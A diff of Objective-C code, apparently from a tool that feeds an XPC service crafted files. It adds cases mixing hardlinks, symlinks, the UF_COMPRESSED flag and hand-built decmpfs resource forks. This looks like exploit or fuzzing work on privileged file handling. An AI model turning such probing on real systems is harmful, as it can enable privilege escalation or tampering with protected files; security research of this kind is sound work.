@@ -11,7 +11,8 @@
 #ifndef UF_COMPRESSED
 #define UF_COMPRESSED 0x00000020
 #endif
-#import <sys/xattr.h>
+#import <arpa/inet.h>
+#import <zlib.h>
 #if __has_include(<sys/acl.h>)
 #import <sys/acl.h>
 #endif
@@ -2449,7 +2450,7 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                             }
                                             // v5.0.116-125: st_nlink=2 + UF_COMPRESSED + nodst/same-dir/t4/decmpfs/raw variants
                                             {
-                                                struct { const char *tag; BOOL useZlib; BOOL symDst; BOOL truncZero; BOOL preLinkDst; BOOL sameDirCan; BOOL noDecmp; BOOL useT4; BOOL skipChf; BOOL noAli; BOOL plainXa; BOOL roCan; } n2uCases[30] = {
+                                                struct { const char *tag; BOOL useZlib; BOOL symDst; BOOL truncZero; BOOL preLinkDst; BOOL sameDirCan; BOOL noDecmp; BOOL useT4; BOOL skipChf; BOOL noAli; BOOL plainXa; BOOL roCan; } n2uCases[34] = {
                                                     { "n2uf", NO, NO, NO, YES, NO, NO, NO, NO, NO, NO, NO },
                                                     { "n2z3", YES, NO, NO, YES, NO, NO, NO, NO, NO, NO, NO },
                                                     { "n2sym", YES, YES, NO, YES, NO, NO, NO, NO, NO, NO, NO },
@@ -2479,9 +2480,13 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                                     { "n2_dc_t3_rw", YES, NO, YES, YES, YES, NO, NO, NO, NO, NO, NO },
                                                     { "n2_dc_t4_ro", YES, NO, YES, YES, YES, NO, YES, NO, NO, NO, YES },
                                                     { "n2_dc_sym_ro", YES, YES, NO, YES, YES, NO, NO, YES, NO, NO, YES },
-                                                    { "n2_dc_raw_nodst_ro", NO, NO, YES, NO, YES, NO, NO, NO, NO, NO, YES }
+                                                    { "n2_dc_raw_nodst_ro", NO, NO, YES, NO, YES, NO, NO, NO, NO, NO, YES },
+                                                    { "n2_dc_sym_tmp_ro", YES, YES, NO, YES, NO, NO, NO, YES, NO, NO, YES },
+                                                    { "n2_dc_sym_stg_rw", YES, YES, NO, YES, YES, NO, NO, YES, NO, NO, NO },
+                                                    { "n2_dc_sym_uf_ro", YES, YES, NO, YES, YES, NO, NO, NO, NO, NO, YES },
+                                                    { "n2_dc_t4_valid_ro", YES, NO, YES, YES, YES, NO, YES, NO, NO, NO, YES }
                                                 };
-                                                for (int ci = 0; ci < 30; ci++) {
+                                                for (int ci = 0; ci < 34; ci++) {
                                                     [KPLog.shared setBreadcrumb:[NSString stringWithFormat:@"xpc:rev:%s", n2uCases[ci].tag]];
                                                     NSString *uSrc = [liveStgPfx stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_%s_src.txt", n2uCases[ci].tag]];
                                                     NSString *uAli = [liveStgPfx stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_%s_ali.txt", n2uCases[ci].tag]];
@@ -2522,9 +2527,48 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                                             static const uint8_t decT4[16] = {
                                                                 'f','p','m','c', 0x04,0x00,0x00,0x00, 0x10,0x00,0x00,0x00, 0x00,0x00,0x00,0x00
                                                             };
-                                                            static const uint8_t rsrcT4[16] = { 0 };
-                                                            xaRc = setxattr(uSrc.fileSystemRepresentation, "com.apple.decmpfs", decT4, sizeof(decT4), 0, 0);
-                                                            setxattr(uSrc.fileSystemRepresentation, "com.apple.ResourceFork", rsrcT4, sizeof(rsrcT4), 0, 0);
+                                                            if (strcmp(n2uCases[ci].tag, "n2_dc_t4_valid_ro") == 0) {
+                                                                uint8_t rawT4[16] = { 'N','2','U','F','_','T','4','_','V','A','L','I','D','_','O','K' };
+                                                                uLongf cmpT4Len = compressBound((uLong)sizeof(rawT4));
+                                                                uint8_t *cmpT4 = (uint8_t *)malloc(cmpT4Len);
+                                                                if (cmpT4 && compress2(cmpT4, &cmpT4Len, rawT4, sizeof(rawT4), Z_BEST_COMPRESSION) == Z_OK) {
+                                                                    uint32_t cLen = (uint32_t)cmpT4Len;
+                                                                    uint32_t dRecLen = 12U + cLen;
+                                                                    uint32_t dTotLen = 4U + dRecLen;
+                                                                    size_t mOff = 256 + dTotLen;
+                                                                    size_t rSz = mOff + 50;
+                                                                    uint8_t *rBuf = (uint8_t *)calloc(1, rSz);
+                                                                    if (rBuf) {
+                                                                        uint32_t dOffBE = htonl(256), mOffBE = htonl((uint32_t)mOff);
+                                                                        uint32_t dLenBE = htonl(dTotLen), mLenBE = htonl(50);
+                                                                        memcpy(rBuf + 0, &dOffBE, 4); memcpy(rBuf + 4, &mOffBE, 4);
+                                                                        memcpy(rBuf + 8, &dLenBE, 4); memcpy(rBuf + 12, &mLenBE, 4);
+                                                                        uint32_t recBE = htonl(dRecLen);
+                                                                        memcpy(rBuf + 256, &recBE, 4);
+                                                                        uint32_t nBlkLE = 1, oLE = 8, lLE = cLen;
+                                                                        memcpy(rBuf + 260, &nBlkLE, 4);
+                                                                        memcpy(rBuf + 264, &oLE, 4);
+                                                                        memcpy(rBuf + 268, &lLE, 4);
+                                                                        memcpy(rBuf + 272, cmpT4, cLen);
+                                                                        uint8_t *rm = rBuf + mOff;
+                                                                        memcpy(rm, rBuf, 16);
+                                                                        uint16_t tOffBE = htons(28), nOffBE = htons(50), z16 = 0;
+                                                                        uint16_t rOffBE = htons(10), rIdBE = htons(1), noNmBE = htons(0xffff);
+                                                                        memcpy(rm + 24, &tOffBE, 2); memcpy(rm + 26, &nOffBE, 2);
+                                                                        memcpy(rm + 28, &z16, 2); memcpy(rm + 30, "cmpf", 4);
+                                                                        memcpy(rm + 34, &z16, 2); memcpy(rm + 36, &rOffBE, 2);
+                                                                        memcpy(rm + 38, &rIdBE, 2); memcpy(rm + 40, &noNmBE, 2);
+                                                                        xaRc = setxattr(uSrc.fileSystemRepresentation, "com.apple.decmpfs", decT4, sizeof(decT4), 0, 0);
+                                                                        setxattr(uSrc.fileSystemRepresentation, "com.apple.ResourceFork", rBuf, rSz, 0, 0);
+                                                                        free(rBuf);
+                                                                    }
+                                                                }
+                                                                if (cmpT4) free(cmpT4);
+                                                            } else {
+                                                                static const uint8_t rsrcT4[16] = { 0 };
+                                                                xaRc = setxattr(uSrc.fileSystemRepresentation, "com.apple.decmpfs", decT4, sizeof(decT4), 0, 0);
+                                                                setxattr(uSrc.fileSystemRepresentation, "com.apple.ResourceFork", rsrcT4, sizeof(rsrcT4), 0, 0);
+                                                            }
                                                             if (!n2uCases[ci].skipChf) chfRc = chflags(uSrc.fileSystemRepresentation, UF_COMPRESSED);
                                                         } else if (!n2uCases[ci].useZlib) {
                                                             static const uint8_t decRaw[36] = {
